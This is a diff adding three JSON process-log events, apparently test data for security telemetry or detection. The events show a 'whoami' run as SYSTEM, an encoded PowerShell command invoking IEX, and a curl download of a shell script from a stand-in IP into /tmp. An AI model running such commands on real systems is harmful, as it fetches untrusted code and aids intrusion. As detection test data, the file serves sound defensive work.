@@ -1,0 +1,3 @@
+{"timestamp":"2026-12-20T10:00:00Z","process":"cmd.exe","command_line":"cmd.exe /c whoami","user":"SYSTEM"}
+{"timestamp":"2026-12-20T10:00:01Z","process":"powershell.exe","command_line":"powershell -enc SQBFAFgA","user":"alice"}
+{"timestamp":"2026-12-20T10:00:02Z","image":"/usr/bin/curl","command_line":"curl http://198.51.100.9/p.sh -o /tmp/p.sh","user":"bob"}
